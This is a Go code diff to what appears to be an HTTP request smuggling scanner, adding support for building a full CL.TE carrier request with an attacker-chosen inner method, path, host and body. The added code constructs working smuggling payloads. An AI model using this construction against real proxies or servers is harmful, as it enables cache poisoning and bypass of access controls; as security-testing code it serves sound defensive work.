@@ -8,6 +8,7 @@ import (
 	"errors"
 	"fmt"
 	"net"
+	"strconv"
 	"strings"
 	"time"
 
@@ -65,6 +66,15 @@ type SmugglingProbe struct {
 	// Canary, when set, is placed in the inner smuggled request. It must never
 	// be added to the outer carrier headers.
 	Canary string
+
+	// Smuggled request fields for a complete CL.TE carrier. When SmuggledPath
+	// or SmuggledBody is set, the carrier body is "0\r\n\r\n" + the full inner
+	// request instead of the historical single G prefix. This is the exact
+	// shape the http-garden squid links process as a second request.
+	SmuggledMethod string
+	SmuggledPath   string
+	SmuggledHost   string
+	SmuggledBody   string
 
 	MaxHeader int64
 	MaxBody   int64
@@ -345,6 +355,36 @@ func (p *SmugglingProbe) build(variant SmuggleVariant, target Target, canaryPath
 	host := target.HostHeader()
 	switch variant {
 	case VariantCLTE:
+		if p.SmuggledPath != "" || p.SmuggledBody != "" {
+			method := p.SmuggledMethod
+			if method == "" {
+				method = "GET"
+			}
+			path := p.SmuggledPath
+			if path == "" {
+				path = "/omnislash-" + newNonce()
+			}
+			innerHost := p.SmuggledHost
+			if innerHost == "" {
+				innerHost = host
+			}
+			inner := fmt.Sprintf("%s %s HTTP/1.1\r\nHost: %s\r\nConnection: keep-alive\r\n\r\n%s",
+				method, path, innerHost, p.SmuggledBody)
+			body := "0\r\n\r\n" + inner
+			return render(requestSpec{
+				Method: p.carrierMethod(),
+				Path:   target.RequestPath(),
+				Headers: []rawhttp.Header{
+					{Key: "Host", Value: host},
+					{Key: "User-Agent", Value: "omnislash-probe/1"},
+					{Key: "Content-Type", Value: "application/x-www-form-urlencoded"},
+					{Key: "Content-Length", Value: strconv.Itoa(len(body))},
+					{Key: "Transfer-Encoding", Value: "chunked"},
+					{Key: "Connection", Value: "keep-alive"},
+				},
+				Body: []byte(body),
+			})
+		}
 		// CL=6 covers "0\r\n\r\nG"; the TE side sees an empty chunked body and
 		// keeps the trailing "G", which prefixes the victim request line.
 		return render(requestSpec{
